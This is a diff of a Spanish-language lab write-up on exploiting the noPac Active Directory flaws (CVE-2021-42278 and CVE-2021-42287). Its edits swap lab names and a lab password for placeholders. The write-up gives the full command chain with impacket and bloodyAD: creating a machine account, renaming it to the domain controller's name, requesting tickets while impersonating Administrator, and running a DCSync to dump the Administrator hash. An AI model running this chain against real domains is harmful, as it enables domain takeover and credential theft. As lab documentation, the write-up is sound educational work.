@@ -16,6 +16,7 @@ Con ella, cualquier usuario del dominio, sin privilegios, consigue un ticket de 
  
 - **CVE-2021-42278**: Active Directory no comprobaba que el `sAMAccountName` de una cuenta de equipo terminara en `$`, así que se podía poner a una cuenta de equipo el nombre del DC sin el `$`.
 - **CVE-2021-42287**: cuando el KDC no encuentra la cuenta que aparece en un TGT, reintenta la búsqueda añadiendo `$` al nombre. Y como el TGT no guardaba quién lo había pedido, nada impedía que esa cuenta fuera otra.
+
 Juntas, hacen que el KDC confunda una cuenta de equipo creada por nosotros con el propio DC.
 
 
@@ -41,59 +42,77 @@ nxc ldap 10.10.10.10 -u usuario -p 'contraseña' -M maq
 
 ## Explotación manual
 
+En los comandos uso nombres genéricos: el dominio es `dominio.local`, el DC es `DC01` (`10.10.10.10`) y `usuario` es la cuenta sin privilegios. Las capturas son del laboratorio en el que lo practiqué, donde el DC se llama `ACADEMY-EA-DC01`; la contraseña y los hashes están tapados.
+
 1. Crear la cuenta de equipo (el MAQ)
 
-```Powershell
-impacket-addcomputer 'INLANEFREIGHT.LOCAL/wley:transporter@4' -method SAMR -computer-name 'ATTACK01$' -computer-pass 'Str0ngPass!' -dc-ip 172.16.5.5
+```bash
+impacket-addcomputer 'dominio.local/usuario:contraseña' -method SAMR -computer-name 'ATTACK01$' -computer-pass 'Str0ngPass!' -dc-ip 10.10.10.10
 ```
 
-![Creación de cuenta de equipo ATTACK01$](./images/noPac1.png)
+![Creación de la cuenta de equipo ATTACK01$](./images/noPac1.png)
 
 Confirmamos la creación de la cuenta de equipo ATTACK01$
 
-![Verficación de la creación de la cuenta de equipo](./images/noPac2.png)
+![Verificación de la creación de la cuenta de equipo](./images/noPac2.png)
 
-2. Vaciar los SPNs
+2. Vaciar los SPN
 
-```Powershell
-bloodyAD --host ACADEMY-EA-DC01.INLANEFREIGHT.LOCAL -d INLANEFREIGHT.LOCAL -u wley -p 'transporter@4' set object 'ATTACK01$' servicePrincipalName
-```
-![Vaciado de SPNs](./images/noPac3.png)
-
-3. Renombrar ATTACK01$ a DC01
-
-```PowerShell
-bloodyAD --host ACADEMY-EA-DC01.INLANEFREIGHT.LOCAL -d INLANEFREIGHT.LOCAL -u wley -p 'transporter@4' set object 'ATTACK01$' sAMAccountName -v 'DC01'
+```bash
+bloodyAD --host 10.10.10.10 -d dominio.local -u usuario -p 'contraseña' set object 'ATTACK01$' servicePrincipalName
 ```
 
-![Modificacion del nombre a DC01](./images/noPac4.png)
+![Vaciado de los SPN](./images/noPac3.png)
 
-Confirmamos el cambio del nombre de la cuenta de equipo
+3. Renombrar ATTACK01$ con el nombre del DC, sin el `$`
 
-![Verificación del cambio de nombre](./images/noPac5.png)
+Tiene que ser exactamente el `sAMAccountName` del DC sin el `$`: en el ejemplo, `DC01`; en la captura, `ACADEMY-EA-DC01`.
 
-4. Solicitar TGT con la cuenta de equipo DC01
-
-```Powershell
-impacket-getTGT INLANEFREIGHT.LOCAL/DC01:'password1234!' -dc-ip 172.16.5.5
+```bash
+bloodyAD --host 10.10.10.10 -d dominio.local -u usuario -p 'contraseña' set object 'ATTACK01$' sAMAccountName -v 'DC01'
 ```
-![Solicitamos el ticket TGT para la cuenta de equipo DC01](./images/noPac6.png)
+
+![Cambio del nombre de la cuenta de equipo al del DC](./images/noPac8.png)
+
+4. Solicitar un TGT con la cuenta de equipo, que ahora se llama DC01
+
+```bash
+impacket-getTGT 'dominio.local/DC01:Str0ngPass!' -dc-ip 10.10.10.10
+```
+
+El TGT se guarda en `DC01.ccache`.
 
 5. Volver a poner el nombre de la cuenta de equipo a ATTACK01$
 
-```Powershell
-bloodyAD --dc-ip 172.16.5.5 -d INLANEFREIGHT.LOCAL -u 'wley' -p 'transporter@4' set object 'DC01' sAMAccountName -v 'ATTACK01$'
+```bash
+bloodyAD --host 10.10.10.10 -d dominio.local -u usuario -p 'contraseña' set object 'DC01' sAMAccountName -v 'ATTACK01$'
 ```
 
-![Cambiamos el nombre de la cuenta de equipo a ATTACK01$](./images/noPac7.png)
+6. Realizamos un S4U2Self: pedimos un "autoticket" en nombre de Administrator
 
-6. Realizamos un S4U2Self (pedir un "autoticket" TGS en nombre del administrador)
+Con `-altservice` cambiamos el servicio del ticket a `cifs/DC01.dominio.local`: como está cifrado con la clave de DC01$, vale para cualquier servicio del DC.
 
-![Solicitamos el autoticket como usuario Administrator y logramos obtener un ticket TGS para la cuenta de dominio](./images/noPac9.png)
+```bash
+export KRB5CCNAME=DC01.ccache
+impacket-getST -self -impersonate Administrator -altservice cifs/DC01.dominio.local -k -no-pass -dc-ip 10.10.10.10 'dominio.local/DC01'
+```
 
-7. Verificamos que hemos obtenido un ticket TGS para la cuenta de dominio como usuario Administrator realizando un DCSync y obteniendo el hash de Administrator.
+![Solicitamos el autoticket como Administrator y obtenemos un ticket de servicio para el DC](./images/noPac9.png)
 
-![Verificación de explotación noPac y DCSync](./images/noPac10.png)
+7. Verificamos que el ticket funciona con un DCSync que devuelve el hash de Administrator
+
+```bash
+# El nombre exacto del .ccache lo indica getST al guardarlo
+export KRB5CCNAME=Administrator@cifs_DC01.dominio.local@DOMINIO.LOCAL.ccache
+impacket-secretsdump -k -no-pass -just-dc-user 'DOMINIO/Administrator' DC01.dominio.local
+```
+
+![Verificación de la explotación de noPac con un DCSync](./images/noPac10.png)
+
+> [!tip] Si algo falla
+> - `KRB_AP_ERR_SKEW`: la hora de tu máquina y la del DC se diferencian en más de 5 minutos. Sincronízala con `sudo ntpdate 10.10.10.10`.
+> - Con `-k`, el nombre `DC01.dominio.local` tiene que resolver: añádelo a `/etc/hosts` si hace falta.
+> - `ERROR_DS_NAME_ERROR_NOT_UNIQUE` en secretsdump: hay más de una cuenta con ese nombre (por ejemplo, en otro dominio del bosque), así que hay que poner delante el dominio NetBIOS (`DOMINIO/Administrator`), como en la captura.
 
 ## Limpieza
  
